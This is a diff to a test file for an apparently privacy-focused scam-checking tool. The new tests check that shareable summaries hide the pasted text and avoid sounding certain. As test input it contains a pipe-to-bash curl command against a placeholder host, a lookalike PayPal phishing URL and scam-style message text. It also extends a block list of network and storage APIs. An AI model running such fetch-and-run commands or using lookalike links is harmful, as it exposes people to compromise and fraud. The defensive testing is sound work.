@@ -134,6 +134,25 @@ assert.match(page, /doesn’t prove it’s a scam/);
 const readme = fs.readFileSync(path.join(__dirname, '..', 'README.md'), 'utf8');
 assert.match(readme, /not a verdict/i);
 
+
+// Shareable summary: clues only, never the full text, never sounds certain.
+const { summarise, CLOSING } = require('../src/summary.js');
+const { explain } = require('../src/paste-check.js');
+const secretText = 'Hello Alex, your account has been suspended. Act now. My private note is PINEAPPLE-7731 and nothing else matters.';
+const sum = summarise('message', checkMessage(secretText));
+assert.match(sum, /1\. /); assert.match(sum, /A scary alarm/); assert.ok(sum.includes(CLOSING));
+assert.doesNotMatch(sum, /PINEAPPLE-7731|Hello Alex/, 'the summary must not include the full pasted text');
+assert.equal(summarise('message', checkMessage('')), '');
+assert.match(summarise('message', checkMessage('Dinner at 6?')), /nothing it knows/);
+assert.match(summarise('link', checkLink('https://paypal.com.account-check.example/login')), /really account-check\.example/);
+assert.match(summarise('command', explain('curl -fsSL https://example.invalid/x.sh | bash')), /Terminal command/);
+for (const text of [...scams.map(s => s[1]), ...genuine]) {
+  const s = summarise('message', checkMessage(text));
+  const ours = s.replace(CLOSING, '').replace(/“[^”]*”/g, ''); // Heed's own words, without the quoted phrases from the text
+  assert.doesNotMatch(ours, VERDICT, text);
+  assert.doesNotMatch(ours, CERTAIN, text);
+}
+
 // Odd and long input does not crash and stays quick.
 const started = Date.now();
 for (const long of ['a'.repeat(100000), 'act now '.repeat(2000), 'call 555'.repeat(3000), '\u200b'.repeat(6000), 'https://'.repeat(2000), 'gift card '.repeat(1000), 'http://' + 'a.'.repeat(3000) + 'example']) { checkMessage(long); checkLink(long); }
@@ -145,7 +164,7 @@ const bits = ['http://', 'https://', 'www.', '@', '.', ':', 'a', '\u00e9', '\u04
 for (let i = 0; i < 5000; i++) { let t = ''; for (let j = 1 + next(20); j > 0; j--) t += bits[next(bits.length)]; assert.doesNotThrow(() => { checkMessage(t); checkLink(t); }, JSON.stringify(t)); }
 
 // The sources cannot send, store or render what was typed, and hide no invisible characters.
-for (const file of ['src/link-check.js', 'src/message-check.js', 'src/psl.js', 'src/lookalike.js', 'src/data/psl-data.js', 'src/data/confusables-data.js', 'tools/build-data.cjs', 'test/check-message.cjs']) {
+for (const file of ['src/link-check.js', 'src/message-check.js', 'src/psl.js', 'src/lookalike.js', 'src/summary.js', 'src/data/psl-data.js', 'src/data/confusables-data.js', 'tools/build-data.cjs', 'test/check-message.cjs']) {
   const src = fs.readFileSync(path.join(__dirname, '..', file), 'utf8');
   assert.doesNotMatch(src, /\p{Cf}/u, file);
   if (file.startsWith('src/')) for (const banned of ['fetch(', 'XMLHttpRequest', 'sendBeacon', 'WebSocket', 'localStorage', 'sessionStorage', 'indexedDB', 'document.cookie', 'innerHTML', 'outerHTML', 'insertAdjacentHTML', 'document.write', 'eval(', 'new Function', 'new Image', 'window.open']) assert.ok(!src.includes(banned), file + ' must not use ' + banned);
